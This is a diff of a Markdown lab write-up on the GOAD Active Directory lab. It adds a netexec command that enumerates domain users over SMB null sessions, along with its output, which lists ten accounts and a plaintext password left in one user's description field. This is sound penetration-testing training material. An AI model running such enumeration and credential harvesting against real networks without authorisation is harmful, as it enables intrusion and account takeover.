@@ -37,8 +37,22 @@ Host number 3's scans (192.168.56.22) show a Microsoft SQL Server with port 1433
 From our netexec scans we immediately see that Null Sessions are enabled. This provides a direct opportunity to enumerate users, groups, password policies, etc. 
 
 ```bash
-nxc smb 192.168.56.10 -u '' -p '' --users
-nxc smb 192.168.56.11 -u '' -p '' --users
+netexec smb 192.168.56.10 192.168.56.11 --users
+SMB         192.168.56.10   445    KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.56.11   445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.56.11   445    WINTERFELL       -Username-                    -Last PW Set-       -BadPW- -Description-                                    
+SMB         192.168.56.11   445    WINTERFELL       Guest                         <never>             0       Built-in account for guest access to the computer/domain
+SMB         192.168.56.11   445    WINTERFELL       arya.stark                    2026-11-18 19:03:37 0       Arya Stark 
+SMB         192.168.56.11   445    WINTERFELL       sansa.stark                   2026-11-18 19:06:38 0       Sansa Stark 
+SMB         192.168.56.11   445    WINTERFELL       brandon.stark                 2026-11-18 19:06:41 0       Brandon Stark 
+SMB         192.168.56.11   445    WINTERFELL       rickon.stark                  2026-11-18 19:06:43 0       Rickon Stark 
+SMB         192.168.56.11   445    WINTERFELL       hodor                         2026-11-18 19:07:19 0       Brainless Giant 
+SMB         192.168.56.11   445    WINTERFELL       jon.snow                      2026-11-18 19:07:04 0       Jon Snow 
+SMB         192.168.56.11   445    WINTERFELL       samwell.tarly                 2026-11-18 19:07:06 0       Samwell Tarly (Password : Heartsbane) 
+SMB         192.168.56.11   445    WINTERFELL       jeor.mormont                  2026-11-18 19:07:09 0       Jeor Mormont 
+SMB         192.168.56.11   445    WINTERFELL       sql_svc                       2026-11-18 19:07:11 0       sql service 
+SMB         192.168.56.11   445    WINTERFELL       [*] Enumerated 10 local users: NORTH
+
 ```
 
 This yielded 10 valid users for the north.sevenkingdoms.local domain, as well as a password in the description field for samwell.tarly. We'll see what he can do later.
